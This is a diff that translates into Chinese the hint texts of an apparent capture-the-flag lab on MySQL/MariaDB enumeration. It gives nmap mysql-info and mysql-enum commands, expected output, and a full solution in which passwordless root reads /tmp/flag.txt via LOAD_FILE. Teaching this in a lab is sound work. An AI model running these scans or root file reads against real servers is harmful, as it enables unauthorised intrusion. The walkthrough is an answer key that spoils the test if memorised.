@@ -24,69 +24,60 @@ hints:
   - id: 1
     unlock_after_minutes: 0
     text: |
-      ## Understanding Database Version Enumeration
+      ## 理解数据库版本枚举
 
-      **Version enumeration** goes beyond simple service detection. While
-      service detection tells you *what* is running, version enumeration
-      tells you *exactly which version* and provides detailed configuration
-      information about the database instance.
+      **版本枚举** 远不止简单的服务探测。服务探测告诉你正在运行 *什么*，而版本枚举告诉你 *具体是哪个版本*，并给出该数据库实例的详细配置信息。
 
-      ### Why Version Enumeration is Critical
+      ### 为什么版本枚举至关重要
 
-      Knowing the exact version of a database server allows you to:
+      掌握数据库服务器的确切版本，可以让你：
 
-      - **Identify known vulnerabilities** (CVEs) for that specific version
-      - **Determine patch level** and whether security updates are applied
-      - **Understand available features** that could be exploited
-      - **Plan targeted attacks** based on version-specific weaknesses
-      - **Assess compliance** with security standards
+      - **识别该版本已知的漏洞**（CVE）
+      - **确定补丁级别**，以及是否安装了安全更新
+      - **了解可被利用的现有功能**
+      - **基于版本特有的弱点规划针对性攻击**
+      - **评估是否符合安全标准**
 
-      ### What Information Can Be Extracted
+      ### 可以提取哪些信息
 
-      Database version enumeration can reveal:
+      数据库版本枚举可以揭示：
 
-      | Information        | Security Relevance                        |
-      |--------------------|-------------------------------------------|
-      | Version number     | Maps to known CVEs and exploits           |
-      | Protocol version   | Determines communication capabilities     |
-      | Server capabilities| Shows what features are enabled            |
-      | Authentication type| Reveals how credentials are handled        |
-      | Character set      | May indicate regional/configuration info  |
-      | Connection ID      | Shows how many connections have been made  |
+      | 信息 | 安全意义 |
+      |------|----------|
+      | 版本号 | 对应已知 CVE 与利用代码 |
+      | 协议版本 | 决定通信能力 |
+      | 服务器能力 | 显示启用了哪些功能 |
+      | 认证类型 | 揭示凭据的处理方式 |
+      | 字符集 | 可能透露区域/配置信息 |
+      | 连接 ID | 显示已建立的连接数量 |
 
-      ### Enumeration vs. Detection
+      ### 枚举与探测的区别
 
-      - **Detection**: "There is a MySQL service on port 3306"
-      - **Enumeration**: "MySQL 5.5.5-10.6.12-MariaDB with protocol 10,
-        supporting SSL, compressed protocol, and interactive client"
+      - **探测**：“3306 端口上有一个 MySQL 服务”
+      - **枚举**：“MySQL 5.5.5-10.6.12-MariaDB，协议 10，支持 SSL、压缩协议与交互式客户端”
 
-      This deeper information is what separates basic scanning from
-      thorough security assessment.
+      正是这些更深入的信息，把基础扫描与彻底的安全评估区分开来。
 
   - id: 2
     unlock_after_minutes: 5
     text: |
-      ## Nmap NSE Scripts for Database Enumeration
+      ## 用于数据库枚举的 Nmap NSE 脚本
 
-      **Nmap Scripting Engine (NSE)** provides specialized scripts for
-      deep enumeration of database services. These scripts go far beyond
-      basic version detection.
+      **Nmap 脚本引擎（NSE）** 提供专用脚本，用于对数据库服务做深度枚举。这些脚本远超基础的版本探测。
 
-      ### What is NSE?
+      ### 什么是 NSE？
 
-      NSE is a powerful framework built into nmap that allows running
-      Lua scripts against discovered services. Scripts are organized
-      into categories:
+      NSE 是内置于 nmap 的强大框架，允许对已发现的服务运行 Lua 脚本。脚本按类别组织：
 
-      | Category   | Description                              |
-      |------------|------------------------------------------|
-      | `auth`     | Authentication-related scripts           |
-      | `default`  | Scripts run with `-sC`                   |
-      | `discovery`| Active service discovery                 |
-      | `safe`     | Scripts that won't crash services        |
-      | `vuln`     | Vulnerability detection scripts          |
+      | 类别 | 说明 |
+      |------|------|
+      | `auth` | 与认证相关的脚本 |
+      | `default` | 使用 `-sC` 时运行的脚本 |
+      | `discovery` | 主动服务发现 |
+      | `safe` | 不会导致服务崩溃的脚本 |
+      | `vuln` | 漏洞检测脚本 |
 
-      ### Using NSE Scripts
+      ### 使用 NSE 脚本
 
       ```bash
       # Run a specific script
@@ -102,142 +93,133 @@ hints:
       nmap --script default -p <port> <target>
       ```
 
-      ### Key MySQL Enumeration Scripts
+      ### 关键 MySQL 枚举脚本
 
-      Nmap includes several scripts specifically for MySQL:
+      Nmap 包含若干专门针对 MySQL 的脚本：
 
-      - `mysql-info` - Retrieves version, protocol, and server info
-      - `mysql-enum` - Enumerates valid MySQL usernames
-      - `mysql-databases` - Lists databases (requires credentials)
-      - `mysql-variables` - Shows server variables (requires credentials)
-      - `mysql-audit` - Performs security audit checks
+      - `mysql-info` - 获取版本、协议与服务器信息
+      - `mysql-enum` - 枚举有效的 MySQL 用户名
+      - `mysql-databases` - 列出数据库（需要凭据）
+      - `mysql-variables` - 显示服务器变量（需要凭据）
+      - `mysql-audit` - 执行安全审计检查
 
-      For this lab, focus on the scripts that do **not** require
-      authentication: `mysql-info` and `mysql-enum`.
+      本练习中，请重点关注**不需要**认证的脚本：`mysql-info` 与 `mysql-enum`。
 
   - id: 3
     unlock_after_minutes: 10
     text: |
-      ## Deep Dive into MySQL Enumeration Scripts
+      ## 深入解析 MySQL 枚举脚本
 
-      ### The mysql-info Script
+      ### mysql-info 脚本
 
-      The `mysql-info` script connects to the MySQL service and extracts
-      the server greeting packet, which contains:
+      `mysql-info` 脚本连接 MySQL 服务并提取服务器问候包，其中包含：
 
       ```bash
       nmap --script mysql-info -p 3306 <target>
       ```
 
-      **Information extracted:**
-      - Protocol version (usually 10 for modern MySQL)
-      - Server version string (e.g., "5.5.5-10.6.12-MariaDB")
-      - Thread/connection ID
-      - Server capabilities (SSL, compression, etc.)
-      - Authentication salt (used in password hashing)
-      - Server status flags
+      **提取的信息：**
+      - 协议版本（现代 MySQL 通常为 10）
+      - 服务器版本字符串（例如 "5.5.5-10.6.12-MariaDB"）
+      - 线程/连接 ID
+      - 服务器能力（SSL、压缩等）
+      - 认证盐值（用于密码哈希）
+      - 服务器状态标志
 
-      ### The mysql-enum Script
+      ### mysql-enum 脚本
 
-      The `mysql-enum` script attempts to enumerate valid usernames by
-      analyzing different error responses:
+      `mysql-enum` 脚本通过分析不同的错误响应来尝试枚举有效用户名：
 
       ```bash
       nmap --script mysql-enum -p 3306 <target>
       ```
 
-      This script exploits a behavior where MySQL returns different
-      error messages for valid vs. invalid usernames, allowing you to
-      discover accounts without knowing passwords.
+      该脚本利用 MySQL 对有效用户名与无效用户名返回不同错误信息这一行为，让你无需知道密码即可发现账户。
 
-      ### Combining Scripts for Maximum Information
+      ### 组合脚本以获取最多信息
 
-      You can run multiple scripts together:
+      你可以同时运行多个脚本：
 
       ```bash
       nmap --script mysql-info,mysql-enum -p 3306 <target>
       ```
 
-      Or combine with version detection for comprehensive results:
+      或与版本探测结合以获得全面的结果：
 
       ```bash
       nmap -sV --script mysql-info,mysql-enum -p 3306 <target>
       ```
 
-      ### Understanding Version Strings
+      ### 理解版本字符串
 
-      MySQL version strings follow this format:
+      MySQL 版本字符串遵循以下格式：
       ```
       Major.Minor.Patch-Distribution
       ```
 
-      For example: `5.5.5-10.6.12-MariaDB`
-      - `5.5.5` - MySQL compatibility version
-      - `10.6.12` - Actual MariaDB version
-      - `MariaDB` - Distribution identifier
+      例如：`5.5.5-10.6.12-MariaDB`
+      - `5.5.5` - MySQL 兼容版本
+      - `10.6.12` - 实际的 MariaDB 版本
+      - `MariaDB` - 发行版标识
 
-      This version information is critical for vulnerability research
-      and planning subsequent attack phases.
+      这些版本信息对漏洞研究以及规划后续攻击阶段至关重要。
 
   - id: 4
     unlock_after_minutes: 15
     text: |
-      ## Step-by-Step Workflow for Version Enumeration
+      ## 版本枚举的分步工作流程
 
-      ### Step 1: Confirm the Service is Running
+      ### 第 1 步：确认服务正在运行
 
-      Before deep enumeration, verify the port is open:
+      在进行深度枚举之前，先确认端口已开放：
 
       ```bash
       nmap -p 3306 <target>
       ```
 
-      Confirm you see `3306/tcp open` in the output.
+      确认输出中出现 `3306/tcp open`。
 
-      ### Step 2: Basic Version Detection
+      ### 第 2 步：基础版本探测
 
-      Run service version detection first:
+      先运行服务版本探测：
 
       ```bash
       nmap -sV -p 3306 <target>
       ```
 
-      This gives you the initial version string from nmap's built-in
-      probe matching.
+      这会借助 nmap 内置的探测指纹匹配给出初始版本字符串。
 
-      ### Step 3: Run mysql-info Script
+      ### 第 3 步：运行 mysql-info 脚本
 
-      Extract detailed server information:
+      提取详细的服务器信息：
 
       ```bash
       nmap --script mysql-info -p 3306 <target>
       ```
 
-      Document the protocol version, capabilities, and status flags.
+      记录协议版本、能力与状态标志。
 
-      ### Step 4: Run mysql-enum Script
+      ### 第 4 步：运行 mysql-enum 脚本
 
-      Attempt to enumerate valid usernames:
+      尝试枚举有效用户名：
 
       ```bash
       nmap --script mysql-enum -p 3306 <target>
       ```
 
-      Note any usernames discovered for use in later labs.
+      记下发现的用户名，供后续练习使用。
 
-      ### Step 5: Combined Comprehensive Scan
+      ### 第 5 步：组合式全面扫描
 
-      Run everything together for a complete picture:
+      一次性运行全部命令以获取完整图景：
 
       ```bash
       nmap -sV --script mysql-info,mysql-enum -p 3306 <target>
       ```
 
-      ### Step 6: Retrieve the Flag
+      ### 第 6 步：获取 Flag
 
-      After successful enumeration, you need to retrieve the flag from
-      `/tmp/flag.txt` on the target. Consider connecting to the database
-      service directly:
+      枚举成功后，你需要从目标上的 `/tmp/flag.txt` 取回 Flag。可以考虑直接连接数据库服务：
 
       ```bash
       # Install MySQL client if needed
@@ -247,79 +229,77 @@ hints:
       mysql --ssl-verify-server-cert=0 -u root -h <target> -e "SELECT LOAD_FILE('/tmp/flag.txt');"
       ```
 
-      ### Step 7: Document Everything
+      ### 第 7 步：记录全部内容
 
-      Record all findings including version numbers, usernames discovered,
-      and server capabilities for your assessment report.
+      记录所有发现，包括版本号、发现的用户名以及服务器能力，写入你的评估报告。
 
   - id: 5
     unlock_after_minutes: 20
     text: |
-      ## Exact Commands for This Lab
+      ## 本练习的确切命令
 
-      Run these commands in sequence against your target:
+      按顺序对目标运行以下命令：
 
-      ### Command 1: Version Detection
+      ### 命令 1：版本探测
 
       ```bash
       nmap -sV -p 3306 <target>
       ```
 
-      ### Command 2: MySQL Info Script
+      ### 命令 2：MySQL Info 脚本
 
       ```bash
       nmap --script mysql-info -p 3306 <target>
       ```
 
-      ### Command 3: MySQL Enumeration Script
+      ### 命令 3：MySQL 枚举脚本
 
       ```bash
       nmap --script mysql-enum -p 3306 <target>
       ```
 
-      ### Command 4: Combined Scan (All-in-One)
+      ### 命令 4：组合扫描（一体化）
 
       ```bash
       nmap -sV -sC --script mysql-info,mysql-enum -p 3306 <target>
       ```
 
-      ### Command 5: Install MySQL Client
+      ### 命令 5：安装 MySQL 客户端
 
-      If the MySQL client is not already installed:
+      如果尚未安装 MySQL 客户端：
 
       ```bash
       sudo apt install -y default-mysql-client
       ```
 
-      ### Command 6: Retrieve the Flag
+      ### 命令 6：获取 Flag
 
-      Connect to the database and read the flag file:
+      连接数据库并读取 Flag 文件：
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u root -h <target> -e "SELECT LOAD_FILE('/tmp/flag.txt');"
       ```
 
-      If root without a password does not work, try:
+      如果 root 无密码无法连接，可以试试：
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u root --password="" -h <target> -e "SELECT LOAD_FILE('/tmp/flag.txt');"
       ```
 
-      Replace `<target>` with the actual IP address of the database
-      server in your lab environment throughout all commands.
+      在以上所有命令中，把 `<target>` 替换为你练习环境中数据库服务器的实际 IP 地址。
 
   - id: 6
     unlock_after_minutes: 25
     text: |
-      ## Complete Solution Walkthrough
+      ## 完整解题过程
 
-      ### Step 1: Version Detection Scan
+      ### 第 1 步：版本探测扫描
 
       ```bash
       nmap -sV -p 3306 <target>
       ```
 
-      **Expected Output:**
+      **预期输出：**
       ```
       Starting Nmap 7.94 ( https://nmap.org )
       Nmap scan report for <target>
@@ -331,13 +311,13 @@ hints:
       Nmap done: 1 IP address (1 host up) scanned in 1.50 seconds
       ```
 
-      ### Step 2: MySQL Info Enumeration
+      ### 第 2 步：MySQL Info 枚举
 
       ```bash
       nmap --script mysql-info -p 3306 <target>
       ```
 
-      **Expected Output:**
+      **预期输出：**
       ```
       PORT     STATE SERVICE
       3306/tcp open  mysql
@@ -351,13 +331,13 @@ hints:
       |_  Salt: <random_salt_value>
       ```
 
-      ### Step 3: Username Enumeration
+      ### 第 3 步：用户名枚举
 
       ```bash
       nmap --script mysql-enum -p 3306 <target>
       ```
 
-      **Expected Output:**
+      **预期输出：**
       ```
       PORT     STATE SERVICE
       3306/tcp open  mysql
@@ -367,13 +347,13 @@ hints:
       |_  Statistics: ...
       ```
 
-      ### Step 4: Retrieve the Flag
+      ### 第 4 步：获取 Flag
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u root -h <target> -e "SELECT LOAD_FILE('/tmp/flag.txt');"
       ```
 
-      **Expected Output:**
+      **预期输出：**
       ```
       +---------------------------------------------------+
       | LOAD_FILE('/tmp/flag.txt')                         |
@@ -382,16 +362,16 @@ hints:
       +---------------------------------------------------+
       ```
 
-      ### Key Takeaways
+      ### 关键要点
 
-      - Nmap NSE scripts provide deep enumeration capabilities
-      - `mysql-info` reveals protocol version, capabilities, and status
-      - `mysql-enum` can discover valid usernames without authentication
-      - Version strings are critical for vulnerability research
-      - MariaDB uses a MySQL-compatible protocol on the same port
-      - Always combine `-sV` with relevant NSE scripts for best results
+      - Nmap NSE 脚本提供深度枚举能力
+      - `mysql-info` 揭示协议版本、能力与状态
+      - `mysql-enum` 无需认证即可发现有效用户名
+      - 版本字符串对漏洞研究至关重要
+      - MariaDB 在同一端口上使用兼容 MySQL 的协议
+      - 始终把 `-sV` 与相关的 NSE 脚本结合使用，以获得最佳结果
 
-      Submit the flag value to complete this lab.
+      提交 Flag 值以完成本练习。
 
 credentials:
   - username: "sa"
